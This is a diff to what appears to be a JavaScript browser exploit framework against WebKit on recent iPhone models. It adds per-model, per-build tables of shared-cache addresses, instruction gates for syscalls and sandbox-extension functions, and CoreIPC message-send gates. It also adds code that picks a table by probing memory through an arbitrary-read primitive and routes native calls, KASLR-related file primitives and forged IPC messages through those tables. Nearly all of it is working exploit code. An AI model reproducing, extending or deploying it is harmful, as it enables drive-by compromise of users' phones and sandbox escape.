+      "mmap": { name: "mmap", slot: 0x1ef77e3f8n, target: 0x239aecc78n, gates: [[0x0n, 0xa9bd57f6dac1a7fen], [0x8n, 0xa9027bfda9014ff4n], [0x10n, 0xaa0403f5910083fdn], [0x18n, 0xaa0103f3aa0303f4n], [0x20n, 0xb4000053370800e3n], [0x28n, 0x528002c0370000d4n]] },
+      "machVmUpdate": { name: "machVmUpdate", slot: 0x269d426c0n, target: 0x239b0581cn, gates: [[0x0n, 0x7103fc1f1400270fn]], extra: [{addr: 0x239b0f458n, q: 0xa9bb6ffcdac1a7fen}] },
+      "sandboxConsume": { name: "sandboxConsume", slot: 0x277569720n, target: 0x2c6ec9560n, gates: [[0x0n, 0xd10183ffdac1a7fen]] },
+      "sandboxIssueFile": { name: "sandboxIssueFile", slot: 0x277569728n, target: 0x2c6ec8e98n, gates: [[0x0n, 0x90000026aa0103e8n]] },
+      "sandboxRelease": { name: "sandboxRelease", slot: 0x277569738n, target: 0x2c6ec97ecn, gates: [[0x0n, 0xd100c3ffdac1a7fen]] },
+      "sandboxContainerPathForPid": { name: "sandboxContainerPathForPid", slot: 0x277569710n, target: 0x2c6ec94e4n, gates: [[0x0n, 0xd10143ffdac1a7fen]] },
+      "open": { name: "open", slot: 0x277569a58n, target: 0x239aec668n, gates: [[0x0n, 0xd10083ffdac1a7fen]] },
+      "mkstempDprotected": { name: "mkstempDprotected", slot: 0x277569a50n, target: 0x187d01004n, gates: [[0x0n, 0xd100c3ffdac1a7fen]] },
+      "fsetxattr": { name: "fsetxattr", slot: 0x2775699a0n, target: 0x239aed8ccn, gates: [[0x0n, 0xd4001001d2801db0n]] },
+      "fsetattrlist": { name: "fsetattrlist", slot: 0x277569998n, target: 0x239aefa20n, gates: [[0x0n, 0xd4001001d2801cb0n]] },
+      "pread": { name: "pread", slot: 0x1ef77e2c0n, target: 0x239ae71b4n, gates: [[0x0n, 0xd4001001d2801330n]] },
+      "close": { name: "close", slot: 0x2775698f0n, target: 0x239ae72a8n, gates: [[0x0n, 0xd4001001d28000d0n]] },
+      "fstat64": { name: "fstat64", slot: 0x1ef77e260n, target: 0x239ae73a4n, gates: [[0x0n, 0xd4001001d2802a70n]] },
+      "unlink": { name: "unlink", slot: 0x1ef77e368n, target: 0x239aec3a0n, gates: [[0x0n, 0xa9bf7bfddac1a7fen]] },
+      "writev": { name: "writev", slot: 0x277569b28n, target: 0x239aed188n, gates: [[0x0n, 0xd4001001d2800f30n]] }
+    },
+    B2_LAYOUT: { CHUNK: 0x2000, P3: 0x680, P: 0x700, B: 0x780, Q: 0x800, P2: 0x900, STAGE: 0x1000, STAGE_LEN: 0x800, X8: 0x1800, X9: 0x1900, SCRATCH: 0x1c00, SCRATCH_LEN: 0x400 },
+    COREIPC_ADDR: {
+      "invoke": { name: "invoke", slot: 0x1e52174b0n, target: 0x1ab8954fcn, gates: [[0x0n, 0xa9bd57f6dac1a7fen]] },
+      "da": { name: "da", slot: 0x1e2250c58n, target: 0x183fdff04n, gates: [[0x0n, 0xb40000c8f9400008n]] },
+      "memset": { name: "memset", slot: 0x1e2e862b0n, target: 0x18c107940n, gates: [[0x0n, 0xb200c3e392401c21n], [0x8n, 0x4e080c209b037c21n]] },
+      "memmove": { name: "memmove", slot: 0x1e2e862a0n, target: 0x18c107fa0n, gates: [[0x0n, 0xeb02007fcb010003n], [0x8n, 0xaa0003e354000e43n]] },
+      webkit: { name: "webkit", slot: null, target: null, data: [
+        { addr: 0x19c56b4acn, hex: "082041391f05007161080054", what: "sendOutgoingMessages +0x48 gate" },
+        { addr: 0x19d866fbcn, hex: "0884009108fddf081f05007161190054", what: "sendMessageImpl m_isValid gate" },
+        { addr: 0x19d8670ccn, hex: "1f0319eb40000054740300b6", what: "sendMessageImpl deque/qos dispatch condition" },
+        { addr: 0x19c5ada88n, hex: "e803002a420340b2030160b2", what: "sendSyncMessage qos optional engaged bit32" }
+      ] }
+    },
+    ERRNO_ADDR: 0x2761346c8n,
+    FTRUNCATE: { name: "ftruncate", slot: 0x1ef77e278n, target: 0x239aee1b0n, gates: [[0x0n, 0xd4001001d2801930n]] },
+    WEBPROCESS_GLOBAL: 0x1ebc0f140n
+  };
+
+  /* A19_PRO_24A437 -- table keyed by platform|build, with read-only variant probe.
+   * A19 Pro|24A437 mixed model layouts: iPhone18,4 (Air/Guava, AIR_24A437) and iPhone18,1/18,2 (layout A, derived from 24A437 iPhone18,1 cache).
+   * Probe reads the model-invariant libsystem_containermanager
+   * __AUTH cell and selects the table whose sandbox target matches.
+   */
+  var A19_PRO_24A437 = {
+    SOURCE: "MEASURED variants: A19 Pro|24A437 mixed model layouts: iPhone18,4 (Air/Guava, AIR_24A437) and iPhone18,1/18,2 (layout A, derived from 24A437 iPhone18,1 cache).",
+    MODELS: ["iPhone18,1", "iPhone18,2", "iPhone18,4"],
+    B2_ADDR: AIR_24A437.B2_ADDR,
+    B2_LAYOUT: AIR_24A437.B2_LAYOUT,
+    COREIPC_ADDR: AIR_24A437.COREIPC_ADDR,
+    ERRNO_ADDR: AIR_24A437.ERRNO_ADDR,
+    FTRUNCATE: AIR_24A437.FTRUNCATE,
+    WEBPROCESS_GLOBAL: AIR_24A437.WEBPROCESS_GLOBAL,
+    variants: [
+      { slot: 0x271421e58n, target: 0x2c34ec560n, table: A19_PRO_24A437_1801 },
+      { slot: 0x271421e58n, target: 0x2c34a7560n, table: AIR_24A437 }
+    ]
+  };
+
+  /* A19_PRO_24A446 -- table keyed by platform|build, with read-only variant probe.
+   * A19 Pro|24A446 mixed model layouts: iPhone18,1/18,2 (layout A) and iPhone18,4 (layout B).
+   * Probe reads the model-invariant libsystem_containermanager
+   * __AUTH cell and selects the table whose sandbox target matches.
+   */
+  var A19_PRO_24A446 = {
+    SOURCE: "MEASURED variants: A19 Pro|24A446 mixed model layouts: iPhone18,1/18,2 (layout A) and iPhone18,4 (layout B).",
+    MODELS: ["iPhone18,1", "iPhone18,2", "iPhone18,4"],
+    B2_ADDR: A19_PRO_24A446_1801.B2_ADDR,
+    B2_LAYOUT: A19_PRO_24A446_1801.B2_LAYOUT,
+    COREIPC_ADDR: A19_PRO_24A446_1801.COREIPC_ADDR,
+    ERRNO_ADDR: A19_PRO_24A446_1801.ERRNO_ADDR,
+    FTRUNCATE: A19_PRO_24A446_1801.FTRUNCATE,
+    WEBPROCESS_GLOBAL: A19_PRO_24A446_1801.WEBPROCESS_GLOBAL,
+    variants: [
+      { slot: 0x271425e48n, target: 0x2c34ec560n, table: A19_PRO_24A446_1801 },
+      { slot: 0x271425e48n, target: 0x2c34a7560n, table: A19_PRO_24A446_1804 }
+    ]
+  };
+
+  /* A19_24A446 -- table keyed by platform|build, with read-only variant probe.
+   * A19|24A446 mixed model layouts: iPhone18,5 (layout B) and iPhone18,3 (layout A).
+   * Probe reads the model-invariant libsystem_containermanager
+   * __AUTH cell and selects the table whose sandbox target matches.
+   */
+  var A19_24A446 = {
+    SOURCE: "MEASURED variants: A19|24A446 mixed model layouts: iPhone18,5 (layout B) and iPhone18,3 (layout A).",
+    MODELS: ["iPhone18,3", "iPhone18,5"],
+    B2_ADDR: A19_24A446_1805.B2_ADDR,
+    B2_LAYOUT: A19_24A446_1805.B2_LAYOUT,
+    COREIPC_ADDR: A19_24A446_1805.COREIPC_ADDR,
+    ERRNO_ADDR: A19_24A446_1805.ERRNO_ADDR,
+    FTRUNCATE: A19_24A446_1805.FTRUNCATE,
+    WEBPROCESS_GLOBAL: A19_24A446_1805.WEBPROCESS_GLOBAL,
+    variants: [
+      { slot: 0x271425e48n, target: 0x2c3163560n, table: A19_24A446_1805 },
+      { slot: 0x271425e48n, target: 0x2c34ec560n, table: A19_24A446_1803 }
+    ]
+  };
+  /* Keyed by the offsets-table key (platform|build), the same id the
+     generated native-call glue carries in its TBL.key.  A build or table key
+     absent here is refused by buildChoice. */
+  var BUILD_TABLES = {
+    "A19 Pro|24A437": A19_PRO_24A437,
+    "vPhone Guava|24A437": AIR_24A437,
+    "A19 Pro|24A446": A19_PRO_24A446,
+    "A19|24A446": A19_24A446,
+    "A19|24A437": A19_24A437_1805,
+    "A19|24B156": A19_24B156_1805,
+    "A20|24A437": A20_24A437_1903,
+    "A20|24A446": A20_24A446_1903,
+    "A20|24A94425": A20_24A94425_1904,
+    "A20|24B156": A20_24B156_1903
+  };
+
+  var DEFAULT_BUILD = "A19 Pro|24A437";
+  /* The algorithm below is table-driven; these aliases name the default
+     table for Node/offline callers.  A browser page is admitted only
+     when its __ncTableKey matches a key here (buildChoice). */
+  var ACTIVE = BUILD_TABLES[DEFAULT_BUILD];
+  var B2_ADDR = ACTIVE.B2_ADDR;
+  var B2_LAYOUT = ACTIVE.B2_LAYOUT;
+  var COREIPC_ADDR = ACTIVE.COREIPC_ADDR;
+  var ERRNO_ADDR = ACTIVE.ERRNO_ADDR;
+  var FTRUNCATE_SPEC = ACTIVE.FTRUNCATE;
+  var WEBPROCESS_GLOBAL = ACTIVE.WEBPROCESS_GLOBAL;
+
+  function buildChoice(win) {
+    var b = "", t = "";
+    try { if (win && win.__ncBuild != null) b = String(win.__ncBuild); }
+    catch (e) {}
+    try { if (win && win.__ncTableKey != null) t = String(win.__ncTableKey); }
+    catch (e) {}
+    if (win && win.__ncSysExtrasSupported === false)
+      return { ok: false, build: b || null, table: t || null,
+               why: "unsupported-build" };
+    if (t) {
+      if (!Object.prototype.hasOwnProperty.call(BUILD_TABLES, t))
+        return { ok: false, build: b || null, table: t,
+                 why: "unsupported-build" };
+      return { ok: true, build: b || null, table: t };
+    }
+    /* legacy pages may carry only __ncBuild (a build id, not a table key) */
+    if (b) {
+      if (Object.prototype.hasOwnProperty.call(BUILD_TABLES, b))
+        return { ok: true, build: b, table: b };
+      if (b === "24A437")
+        return { ok: true, build: b, table: DEFAULT_BUILD };
+      return { ok: false, build: b, table: null, why: "unsupported-build" };
+    }
+    return { ok: true, build: DEFAULT_BUILD, table: DEFAULT_BUILD };
+  }
+  function supportedBuilds() {
+    var out = [];
+    for (var k in BUILD_TABLES)
+      if (Object.prototype.hasOwnProperty.call(BUILD_TABLES, k)) out.push(k);
+    return out;
+  }
+  /* Select the concrete per-model table for a window.  Keys whose models share
+     one cache layout return their table directly; mixed-layout keys carry a
+     read-only variant probe at a model-invariant shared-cache __AUTH cell
+     (masked qword == target + S).  A successful probe that matches no variant
+     fails closed; if the probe cannot be read at all (offline/minimal test
+     windows) the key's top-level table is used and the normal gates still
+     fail closed on unreadable targets. */
+  function tableForWin(win) {
+    var choice = buildChoice(win);
+    if (!choice.ok) return null;
+    var ent = BUILD_TABLES[choice.table];
+    if (!ent) return null;
+    if (!ent.variants || !ent.variants.length) return ent;
+    var pg = null;
+    try { pg = win && win.__pg; } catch (eP) {}
+    if (!pg || pg.g !== 1) return ent;
+    var S = toBig(pg.S);
+    if (S === null || S < 0n || S >= 0x20000000n || (S & 0x3fffn) !== 0n)
+      return ent;
+    var R = null;
+    try { R = win.__rr || win.read64Any; } catch (eR) {}
+    if (typeof R !== "function") return ent;
+    var any = false;
+    for (var i = 0; i < ent.variants.length; i++) {
+      var v = ent.variants[i], q = null;
+      try { q = R(v.slot + S); } catch (eQ) { q = null; }
+      if (q === null || q === undefined) continue;
+      any = true;
+      try {
+        var qb = BigInt(q);
+        if ((qb & MASK39) === (v.target + S)) return v.table;
+      } catch (eB) {}
+    }
+    return any ? null : ent;
+  }
 
   var B2_NAMES = {
     "memset": "memset", "__platform_memset": "memset",
@@ -232,44 +1056,6 @@
     "writev": "writev", "_writev": "writev"
   };
 
-  var B2_LAYOUT = {
-    CHUNK: 0x2000, P3: 0x680, P: 0x700, B: 0x780, Q: 0x800,
-    P2: 0x900, STAGE: 0x1000, STAGE_LEN: 0x800,
-    X8: 0x1800, X9: 0x1900, SCRATCH: 0x1c00, SCRATCH_LEN: 0x400
-  };
-
-  /* ---- CoreIPC / A1 Air 24A437 table -------------------------------- */
-  var COREIPC_ADDR = {
-    invoke: {
-      name: "invoke", slot: 0x1ebecba28n, target: 0x1abde7cd8n,
-      gates: [[0n, 0xa9bd57f6d503237fn]]
-    },
-    da: {
-      name: "da", slot: 0x1e8fe5fc8n, target: 0x184191238n,
-      gates: [[0n, 0xb40000c8f9400008n]]
-    },
-    memset: {
-      name: "memset", slot: 0x1e9c0cc88n, target: 0x18c377940n,
-      gates: [[0n, 0xb200c3e392401c21n], [8n, 0x4e080c209b037c21n]]
-    },
-    memmove: {
-      name: "memmove", slot: 0x1e9c0cc78n, target: 0x18c377fa0n,
-      gates: [[0n, 0xeb02007fcb010003n], [8n, 0xaa0003e354000e43n]]
-    },
-    webkit: {
-      name: "webkit", slot: null, target: null,
-      data: [
-        { addr: 0x19cae3b9cn, hex: "082041391f05007161080054",
-          what: "sendOutgoingMessages +0x48 gate" },
-        { addr: 0x19de24044n, hex: "0884009108fddf081f050071a1190054",
-          what: "sendMessageImpl m_isValid gate" },
-        { addr: 0x19de24154n, hex: "1f0319eb40000054740300b6",
-          what: "sendMessageImpl deque/qos dispatch condition" },
-        { addr: 0x19cb26ee8n, hex: "8a85d794e803002a420340b2030160b2",
-          what: "sendSyncMessage qos optional engaged bit32" }
-      ]
-    }
-  };
 
   /* ---- small helpers -------------------------------------------------- */
   function hx(v) {
@@ -462,9 +1248,11 @@
       var SegCtor = (win.Intl && win.Intl.Segmenter) ||
              (typeof Intl !== "undefined" && Intl.Segmenter) || null;
       var segInst = getSeg(win, SegCtor);
+      var TB = tableForWin(win);
+      if (!TB) return { e: "unsupported-build", S: hx(S) };
       return {
         win: win, pg: pg, R: R, A: A, X: X, V: X.V, f: X.f,
-        bits: X.bits, mk: X.mk, S: S, pf: pf,
+        bits: X.bits, mk: X.mk, S: S, pf: pf, T: TB,
         Seg: SegCtor, segInst: segInst
       };
     } catch (e) {
@@ -582,7 +1370,7 @@
   }
 
   function gateSpec(env, mem, key) {
-    var spec = B2_ADDR[key] || COREIPC_ADDR[key];
+    var spec = env.T.B2_ADDR[key] || env.T.COREIPC_ADDR[key];
     if (!spec) return { name: key, ok: false, why: "unknown-spec" };
     var g = gateOne(env, mem, spec, spec.slot, spec.target, spec.gates,
                     spec.extra, spec.tail);
@@ -603,7 +1391,7 @@
   }
 
   function gateWebkit(env, mem) {
-    var rows = COREIPC_ADDR.webkit.data;
+    var rows = env.T.COREIPC_ADDR.webkit.data;
     var out = { name: "webkit", ok: true, checks: [] };
     if (!mem || !mem.ready) { out.ok = false; out.why = "no-mem"; return out; }
     for (var i = 0; i < rows.length; i++) {
@@ -854,6 +1642,8 @@
 
   /* ---- B2 API ----------------------------------------------------------- */
   function makeB2(win) {
+    var TB = tableForWin(win) || ACTIVE;
+    var B2_ADDR = TB.B2_ADDR, B2_LAYOUT = TB.B2_LAYOUT;
     function fail(e, extra) {
       var o = { ok: false, e: e };
       if (extra) for (var k in extra) if (extra[k] !== undefined) o[k] = extra[k];
@@ -1604,7 +2394,7 @@
    * This is generic syscall introspection, not KASLR state: exposed at
    * sys.errno()/sys.errnoName(), with numeric errno attached to failed
    * KASLR file-primitive results for convenience. */
-  var ERRNO_ADDR = 0x2702346c8n;
+  /* ERRNO_ADDR comes from BUILD_TABLES[build].ERRNO_ADDR. */
   var ERRNO_NAMES = {
     1: "EPERM", 2: "ENOENT", 5: "EIO", 9: "EBADF", 12: "ENOMEM",
     13: "EACCES", 16: "EBUSY", 17: "EEXIST", 18: "EXDEV", 20: "ENOTDIR",
@@ -1620,7 +2410,7 @@
   function readErrno(win) {
     var env = makeEnv(win);
     if (env.e) return { ok: false, e: env.e, env: env };
-    var live = ERRNO_ADDR + env.S;
+    var live = env.T.ERRNO_ADDR + env.S;
     var q = readQAny(env, null, live);
     if (q === null || q === undefined) {
       try {
@@ -1654,6 +2444,8 @@
 
   function makeKaslr(win, b2) {
     win = win || root;
+    var TB = tableForWin(win) || ACTIVE;
+    var FTRUNCATE_SPEC = TB.FTRUNCATE;
     var state = { root: null, buf: null, view: null, data: null, seq: 0,
                   kvaBand: 0xfffffe0000000000n };
     function fail(e, extra) {
@@ -2022,9 +2814,7 @@
     function ftruncateFd(fd, len) {
       len = len == null ? 1n : toBig(len);
       if (len === null || len <= 0n) return fail("arg");
-      var r = b2.call({ name: "ftruncate", slot: 0x1e84fc338n,
-                        target: 0x237eff354n,
-                        gates: [[0n, 0xd4001001d2801930n]] },
+      var r = b2.call(FTRUNCATE_SPEC,
                       { x0: BigInt(fd), x1: len, x2: 0n, x3: 0n, x4: 0n, x5: 0n }, {});
       if (!r.ok) return fail("call", { r: r });
       if (retInt(r) !== 0)
@@ -2606,6 +3396,9 @@
   }
 
   function makeCoreIPC(win, b2api) {
+    var TB = tableForWin(win) || ACTIVE;
+    var B2_LAYOUT = TB.B2_LAYOUT, COREIPC_ADDR = TB.COREIPC_ADDR,
+        WEBPROCESS_GLOBAL = TB.WEBPROCESS_GLOBAL;
     function fail(e, extra) {
       var o = { ok: false, e: e };
       if (extra) for (var k in extra) if (extra[k] !== undefined) o[k] = extra[k];
@@ -2751,7 +3544,7 @@
         var webPage = isAddr(wpBase) ? (wpBase - 0x10n) : null;
         var wp30 = webPage ? readQ(env, mem, webPage + 0x30n) : null;
         var wp38 = webPage ? readQ(env, mem, webPage + 0x38n) : null;
-        var wp = readPtr(env, mem, 0x1e49e7610n + env.S);
+        var wp = readPtr(env, mem, WEBPROCESS_GLOBAL + env.S);
         var conn = wp ? readPtr(env, mem, wp + 0x28n) : null;
         if (!wp || !conn || pageID == null || frameID == null)
           return { e: "anchor2", wp: hx(wp), conn: hx(conn),
@@ -2835,7 +3628,7 @@
     }
     function netAnchorWith(env, mem) {
       try {
-        var wp = readPtr(env, mem, 0x1e49e7610n + env.S);
+        var wp = readPtr(env, mem, WEBPROCESS_GLOBAL + env.S);
         if (!wp) return { e: "no-wp" };
         var netObj = readPtr(env, mem, wp + 0x150n);
         var netConn = netObj ? readPtr(env, mem, netObj + 0x18n) : null;
@@ -3203,8 +3996,12 @@
           var wk4 = wake(opts);
           return fail("encsnap-verify", { fix: fix4, wake: wk4 });
         }
-        var maxLen = Number(m.size) > paddedLen ? Number(m.size) : paddedLen;
-        var snapLen = Number(m.bodyCap < BigInt(maxLen) ? m.bodyCap : BigInt(maxLen));
+        /* Only the paddedLen bytes we overwrite need snapshot/restore.  A
+         * queued WebKit 27.2.1 OOL encoder can advertise bodyCap 9936 while
+         * its body is small; snapshotting max(size, bodyCap) exceeded
+         * readBytes' 0x1000 scratch cap and aborted every CoreIPC send with
+         * bodysnap {e:"len", len:9936}. */
+        var snapLen = paddedLen;
         if (snapLen < 16) snapLen = 16;
         var bodySnap = mem.readBytes(m.bodyBase, snapLen);
         if (!bodySnap.ok) {
@@ -4591,6 +5388,18 @@
 
   function makeApi(win) {
     win = win || root;
+    var choice = buildChoice(win);
+    if (!choice.ok) {
+      return { VERSION: VERSION, supported: false, build: choice.build,
+               error: choice.why, support: supportedBuilds(),
+               attach: function () { return false; } };
+    }
+    var TB = tableForWin(win);
+    if (!TB) {
+      return { VERSION: VERSION, supported: false, build: choice.build,
+               error: "unsupported-build", support: supportedBuilds(),
+               attach: function () { return false; } };
+    }
     var b2 = makeB2(win);
     var kaslr = makeKaslr(win, b2);
     var coreipc = makeCoreIPC(win, b2);
@@ -4600,7 +5409,7 @@
       b2: b2,
       kaslr: kaslr,
       coreipc: coreipc,
-      ERRNO_ADDR: "0x" + ERRNO_ADDR.toString(16),
+      ERRNO_ADDR: "0x" + TB.ERRNO_ADDR.toString(16),
       errno: function () { return readErrno(api.win); },
       errnoName: errnoName,
       gates: function () {
@@ -4609,6 +5418,7 @@
       },
       attach: function (sysObj, targetWin) {
         var tw = targetWin || win;
+        if (!buildChoice(tw).ok || !tableForWin(tw)) return false;
         var s = sysObj || (tw && (tw.sys || tw.NCSYS)) || null;
         if (!s || (typeof s !== "object" && typeof s !== "function")) return false;
         try {
@@ -4652,6 +5462,11 @@
   return {
     VERSION: VERSION,
     MASK: MASK39,
+    BUILD: DEFAULT_BUILD,
+    BUILD_TABLES: BUILD_TABLES,
+    buildChoice: buildChoice,
+    tableForWin: tableForWin,
+    supportedBuilds: supportedBuilds,
     B2_ADDR: B2_ADDR,
     B2_LAYOUT: B2_LAYOUT,
     B2_NAMES: B2_NAMES,
